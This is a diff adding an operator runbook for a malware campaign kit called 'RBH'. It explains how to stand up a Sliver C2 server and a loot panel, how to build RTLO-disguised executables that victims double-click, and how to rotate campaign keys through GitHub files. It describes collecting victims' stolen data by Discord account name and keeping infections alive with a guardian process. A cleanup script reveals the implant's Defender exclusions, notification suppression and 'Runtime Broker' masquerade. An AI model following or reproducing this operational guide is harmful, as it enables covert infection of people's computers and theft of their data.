@@ -1,0 +1,101 @@
+# RBH — Operator Runbook
+
+Everything you actually do. The kit handles the rest.
+
+---
+
+## 1. Fresh VPS (or disaster recovery)
+
+```bash
+# transfer rbh-vps-kit.zip to the box, then:
+python3 -m zipfile -e rbh-vps-kit.zip /opt/rbh-kit    # or: unzip rbh-vps-kit.zip -d /opt/rbh-kit
+cd /opt/rbh-kit && sudo bash setup.sh                  # NOT ./setup.sh — zips carry no exec bit
+```
+
+Wait for `[+] setup complete`. That's the whole install: packages, toolchain,
+nginx + gate, sliver (old implant keys restored), panel, first build, daily
+timer. Nothing else to run.
+
+## 2. Going live
+
+| # | action |
+|---|---|
+| 1 | Open **10013** (pull + panel + loot), **8888** (C2), **31337** (operator client) on the box's firewall |
+| 2 | GitHub `vps.txt` → `base=http://<ip>:10013` and `key=` **matching the campaign key** |
+| 3 | GitHub `c2.txt` → `<ip>:8888` |
+| 4 | Panel → Settings → set **Key** to the same campaign key (and Base URL to the box's) |
+| 5 | Panel → Rotate now (or `sudo /opt/rbh-builder/tools/rotate.sh`) so artifacts bake the values |
+| 6 | Done — everything resolves from GitHub at runtime |
+
+## 3. Daily operator work (panel: `http://<ip>:10013/panel`)
+
+**One-liner delivery** — Dashboard shows the current daily launch token.
+The line is `stage1-run.exe --rbh-run=<token>`. Token rotates daily at
+03:17 UTC; yesterday's line is dead.
+
+**Binder delivery** — Binders tab → upload decoy, pick type, set display
+name → Build → download the RTLO exe (shows the fake extension in Explorer).
+Victim double-clicks; the chain does the rest.
+
+**Loot** — Loot tab lists every machine by Discord account name (falls back
+to hostname, then serial). Download decrypts the blob per request; nothing
+sensitive sits in plaintext on the server. Blobs older than 7 days prune
+automatically.
+
+**Sessions** — sliver client on your PC points at the operator cfg
+(panel → opcfg), connects to `<ip>:31337`.
+
+## 4. Campaign rotation (key or host change)
+
+1. Edit GitHub `vps.txt` (`base=` / `key=`) and/or `c2.txt`.
+2. Panel → Settings → set the matching Key/Base URL.
+3. Rotate once — baked fallbacks, nginx gate and artifacts all move together.
+
+The pull key must **always agree** between GitHub `vps.txt` and the panel's
+campaign key, or pulls 403.
+
+## 5. After testing on your own machine (wipe)
+
+Run as admin — removes every artifact and restores Defender:
+
+```powershell
+Stop-Process -Name RuntimeBrokerHost,Active -Force -EA SilentlyContinue
+Unregister-ScheduledTask -TaskName "Runtime Broker" -Confirm:$false -EA SilentlyContinue
+Remove-Item C:\Windows\System32\RuntimeBrokerHost.exe, C:\Windows\System32\RuntimeBrokerHost.dll -Force -EA SilentlyContinue
+foreach ($h in 'HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\Exclusions\Paths',
+               'HKLM:\SOFTWARE\Microsoft\Windows Defender\Exclusions\Paths') {
+    Remove-ItemProperty $h -Name 'C:\' -EA SilentlyContinue }
+foreach ($h in 'HKLM:\SOFTWARE\Policies\Microsoft\Windows Defender\UX Configuration',
+               'HKLM:\SOFTWARE\Microsoft\Windows Defender\UX Configuration') {
+    Remove-ItemProperty $h -Name 'Notification_Suppress' -EA SilentlyContinue }
+Remove-Item "$env:LOCALAPPDATA\pnpm\bin\Active.exe" -Force -EA SilentlyContinue
+Remove-Item "$env:TEMP\rbhloot" -Recurse -Force -EA SilentlyContinue
+```
+
+Then **reboot**. Tamper Protection blocks re-enabling real-time protection
+from a session — a restart restores it automatically. Verify:
+`Get-MpComputerStatus | Select RealTimeProtectionEnabled` → True.
+
+## 6. When something breaks
+
+| symptom | cause | fix |
+|---|---|---|
+| pulls 403 | GitHub key ≠ panel key | sync them, rotate once |
+| no session, pulls 200 | beacon can't reach C2 | `c2.txt` points at the right `<ip>:8888` |
+| chain dies after stage 1 pull | server serving a stale build | re-sync: `cp /opt/rbh-builder/out/* /srv/payload/<build>/` or rotate |
+| loot page empty | panel just restarted mid-name-cache | refresh; names cache once per blob |
+| panel down | `systemctl status rbh-panel` | `journalctl -u rbh-panel -n 20` |
+| WSL "VPS" unreachable after reboot | WSL IP moved | re-wire the host portproxy to the new `wsl hostname -I` |
+
+## 7. What runs without you
+
+- Daily 03:17 UTC: rebuild, new build id + token, publish, gate re-render,
+  48 h build prune, 7 d loot prune. `flock`-guarded, panel-safe.
+- Guardian: heartbeat watch (60 s), relaunches the payload, single global
+  mutex — one instance per machine ever.
+- Old implants re-register automatically after any VPS rebuild.
+
+---
+
+Kit zip: `rbh-vps-kit.zip` (222 MB) — one file, any box, back online in one
+command. Source: GitHub `procatt182/s-source`. Nothing else to remember.
